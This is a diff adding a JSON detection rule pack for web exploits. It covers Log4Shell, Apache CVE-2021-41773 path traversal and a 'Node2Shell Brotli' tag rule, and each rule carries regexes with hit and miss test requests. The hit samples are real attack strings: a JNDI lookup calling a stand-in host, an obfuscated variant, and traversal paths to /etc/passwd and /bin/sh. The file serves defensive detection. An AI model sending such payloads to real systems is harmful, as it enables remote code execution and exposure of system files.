@@ -1,0 +1,93 @@
+{
+  "pack_version": 1,
+  "created_at": "2026-03-27T00:00:00Z",
+  "rules": [
+    {
+      "id": "log4shell",
+      "rev": 1,
+      "cve": ["CVE-2021-44228"],
+      "title": "Log4Shell (Apache Log4j)",
+      "kind": "exploit",
+      "confidence": "high",
+      "service": "http",
+      "requires": [],
+      "any": [
+        {"field": "headers", "op": "regex", "value": "(?i)\\$\\{(?:jndi|\\$\\{|lower:|upper:|::-j)"},
+        {"field": "ua", "op": "regex", "value": "(?i)\\$\\{(?:jndi|\\$\\{|lower:|upper:|::-j)"},
+        {"field": "body", "op": "regex", "value": "(?i)\\$\\{(?:jndi|\\$\\{|lower:|upper:|::-j)"},
+        {"field": "query", "op": "regex", "value": "(?i)\\$\\{(?:jndi|\\$\\{|lower:|upper:|::-j)"},
+        {"field": "path", "op": "regex", "value": "(?i)\\$\\{(?:jndi|\\$\\{|lower:|upper:|::-j)"}
+      ],
+      "examples": {
+        "hit": [
+          {
+            "method": "GET",
+            "path": "/",
+            "headers": {"User-Agent": "${jndi:ldap://evil.example/a}"}
+          },
+          {
+            "method": "GET",
+            "path": "/${${::-j}ndi:ldap://x/a}"
+          }
+        ],
+        "miss": [
+          {"method": "GET", "path": "/", "headers": {"User-Agent": "Mozilla/5.0"}},
+          {"method": "GET", "path": "/jndi-docs", "body": "about jndi without payload"},
+          {"method": "POST", "path": "/", "query": "q=hello", "body": "plain"}
+        ]
+      }
+    },
+    {
+      "id": "node2shell-brotli-tag",
+      "rev": 1,
+      "cve": ["CVE-2026-111497"],
+      "title": "Node2Shell Brotli (CVE-2026-111497)",
+      "kind": "exploit",
+      "confidence": "medium",
+      "service": "http",
+      "requires": [],
+      "all": [
+        {"field": "attack", "op": "eq", "value": "node2shell"},
+        {"field": "attack_kind", "op": "eq", "value": "brotli"}
+      ],
+      "examples": {
+        "hit": [
+          {"method": "POST", "path": "/_next/", "attack": "node2shell", "attack_kind": "brotli"},
+          {"method": "POST", "path": "/", "attack": "node2shell", "attack_kind": "brotli", "body": ""}
+        ],
+        "miss": [
+          {"method": "POST", "path": "/_next/", "attack": "node2shell", "attack_kind": "rsc"},
+          {"method": "POST", "path": "/", "attack": "node2shell", "attack_kind": "rce"},
+          {"method": "POST", "path": "/", "attack": "php2shell"}
+        ]
+      }
+    },
+    {
+      "id": "apache-traversal-41773",
+      "rev": 1,
+      "cve": ["CVE-2021-41773"],
+      "title": "Apache HTTP Server Path Traversal",
+      "kind": "exploit",
+      "confidence": "high",
+      "service": "http",
+      "requires": ["raw_path"],
+      "all": [
+        {"field": "method", "op": "eq", "value": "GET"}
+      ],
+      "any": [
+        {"field": "path", "op": "regex", "value": "(?i)^/(cgi-bin|icons)/(.*/)?(\\.\\./|%2e%2e/|%2e\\./|\\.%2e/)"}
+      ],
+      "examples": {
+        "hit": [
+          {"method": "GET", "path": "/cgi-bin/.%2e/.%2e/etc/passwd"},
+          {"method": "GET", "path": "/icons/%2e%2e/%2e%2e/bin/sh"}
+        ],
+        "miss": [
+          {"method": "POST", "path": "/cgi-bin/.%2e/.%2e/etc/passwd"},
+          {"method": "GET", "path": "/cgi-bin/status"},
+          {"method": "GET", "path": "/icons/apache.png"}
+        ]
+      }
+    }
+  ]
+}
